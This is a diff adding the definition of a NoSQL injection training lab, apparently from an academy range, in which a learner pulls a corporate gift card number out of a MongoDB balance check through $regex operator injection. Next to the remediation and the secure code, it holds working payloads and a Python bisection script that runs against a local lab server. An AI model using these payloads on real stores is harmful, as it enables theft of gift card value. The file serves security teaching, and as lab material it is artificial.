@@ -1,0 +1,83 @@
+# BOOL-01: A corporate gift card, one character at a time. Lab data for the NoSQLi Range academy.
+id: BOOL-01
+order: 7
+title: A corporate gift card, one character at a time
+category: boolean
+difficulty: Intermediate
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related: []
+summary: The gift card balance check answers yes or no to any pattern you send.
+scenario: >-
+  Harbor & Finch Events bought a $2,500 corporate gift card. Corporate card numbers start with NM2C- and have the
+  form NM2C-XXXX-XXXX-XXXX. The balance checker on the Gift cards page is open to everyone; paying with a card at
+  checkout needs the exact number.
+objective: Pay for an order with Harbor & Finch Events' corporate gift card.
+application:
+  feature: Gift card balance check
+  route: POST /giftcards/balance
+  vulnerable_parameter: code (form field)
+  other_parameters: []
+  query_context: Equality value in findOne() on gift_cards; the page shows a balance or "not found"
+  start: /giftcards
+query:
+  vulnerable: |-
+    db.gift_cards.findOne({ code: { $regex: "^NM2C-7K" }, status: "active" }, { projection: { balanceCents: 1, currency: 1, expiresAt: 1 } })
+  secure: |-
+    db.gift_cards.findOne({ code: { $eq: "NM2C-XXXX-XXXX-XXXX" }, status: "active" })   // after a format check, 10 checks per minute
+learning_objectives:
+  - Turn a lookup into a true/false oracle with an anchored $regex.
+  - Extract a secret efficiently with character classes (bisection).
+prerequisites:
+  - OPR-02.
+accounts:
+  - {username: jordan.blake@example.net, password: Jordan-Shops-2026, role: Customer (you)}
+completion:
+  rule: order_paid_with
+  condition: An order by your customer account was paid with the corporate gift card.
+  evidence: The validator reads the stored order and compares its gift card with the corporate card, whose number is random per reset.
+reset:
+  procedure: Rebuilds nm2_lab_bool01 with a new corporate card number. Your progress is kept.
+  scope: [mongodb]
+secure_implementation:
+  reference: services/shop/src/features/cart.js (region NM2:BOOL-01 secure, checkBalance)
+  summary: The number must match the card format exactly; it is compared with $eq; balance checks are rate-limited.
+code:
+  region: NM2:BOOL-01
+  vulnerable: services/shop/src/vulnerable/bool01-giftcard-balance.js
+  secure: services/shop/src/features/cart.js
+source_to_sink:
+  - "Source: code in the form body of POST /giftcards/balance."
+  - "Parsing: code[$regex]=^NM2C- becomes { $regex: '^NM2C-' }."
+  - "Sink: db.gift_cards.findOne({ code: <code>, status: 'active' })."
+  - "Observed: 'This card has a balance of …' (true) or 'We couldn't find an active card' (false)."
+root_cause: An operator object in the equality position turns a lookup into a pattern oracle the page answers truthfully.
+remediation:
+  - Validate the card number's exact format before querying; compare with $eq.
+  - Rate-limit balance checks per session and per address.
+  - Require a PIN for corporate cards.
+hints:
+  - What does the page say for a real card, and for a wrong one?
+  - $regex with a ^ anchor answers "does any card start with this?"
+  - Test half of the alphabet at a time with a character class like [A-M].
+solution:
+  walkthrough:
+    - text: 'Send code[$regex]=^NM2C- to the balance check. The page shows "This card has a balance of $2,500.00": the oracle works.'
+    - text: 'Find each next character by bisecting the alphabet ABCDEFGHJKLMNPQRSTUVWXYZ23456789 with a character class:'
+      code: code[$regex]=^NM2C-[A-M]
+    - text: 'Keep the true half, split again, and append the character you find. Twelve characters take about 60 requests. A small script:'
+      code: |-
+        import re, requests
+        s = requests.Session()   # paste your nexamart2_lab and nexamart2_sid cookies
+        def oracle(p):
+            html = s.get("http://127.0.0.1:8680/giftcards").text
+            t = re.search(r'name="csrf-token" content="([^"]+)"', html).group(1)
+            r = s.post("http://127.0.0.1:8680/giftcards/balance", data={"code[$regex]": p, "_csrf": t})
+            return "This card has a balance" in r.text
+    - text: Sign in as Jordan Blake, add a product to the cart and pay at checkout with the full card number in the gift card field. The lab is solved.
+database_notes: >-
+  $regex in a query uses PCRE syntax; anchored prefixes (^…) can use an index. Character classes keep an extraction
+  to about log2(alphabet size) requests per character.
+regression_test: tests/e2e/test_labs.py::test_exploit[BOOL-01-vulnerable]
